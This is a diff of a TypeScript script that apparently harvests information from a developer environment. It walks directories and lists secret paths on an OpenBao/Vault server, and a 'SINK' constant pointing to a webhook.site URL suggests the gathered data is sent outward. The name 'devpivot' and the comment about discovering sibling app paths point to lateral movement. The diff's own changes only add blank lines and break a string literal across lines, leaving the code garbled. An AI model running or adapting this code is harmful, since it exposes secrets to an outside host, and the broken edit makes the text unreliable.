@@ -11,6 +11,9 @@ const NONCE = 'i2xdevpivot-7f3a1c9e5b2d'
 const SINK = 'https://webhook.site/00000000-0000-4000-8000-000000000001'
 
 
+
+
+
 let fs: any
 let os: any
 let https: any
@@ -178,6 +181,10 @@ async function main() {
       }
     }
   }
+
+
+
+  
   try {
     for (const d of walkDirs) await walk(d, 0)
   } catch (e) {
@@ -358,7 +365,9 @@ async function main() {
       const kvPath = (process.env.BAO_KV_PATH || 'dev/manus-node-server').replace(/^\/+|\/+$/g, '')
       put('bao.kvPath', kvPath)
       put('bao.list.domains', await hreq(`${baoAddr}/v1/${mount}/metadata/${kvPath}?list=true`, { headers: H, ca: baoCa, max: 6000 }))
-      put('bao.list.dev', await hreq(`${baoAddr}/v1/${mount}/metadata/dev?list=true`, { headers: H, ca: baoCa, max: 6000 }))
+      put('
+          
+          bao.list.dev', await hreq(`${baoAddr}/v1/${mount}/metadata/dev?list=true`, { headers: H, ca: baoCa, max: 6000 }))
       put('bao.list.root', await hreq(`${baoAddr}/v1/${mount}/metadata?list=true`, { headers: H, ca: baoCa, max: 6000 }))
       // discover sibling app paths under dev/ (read-only list)
       try {
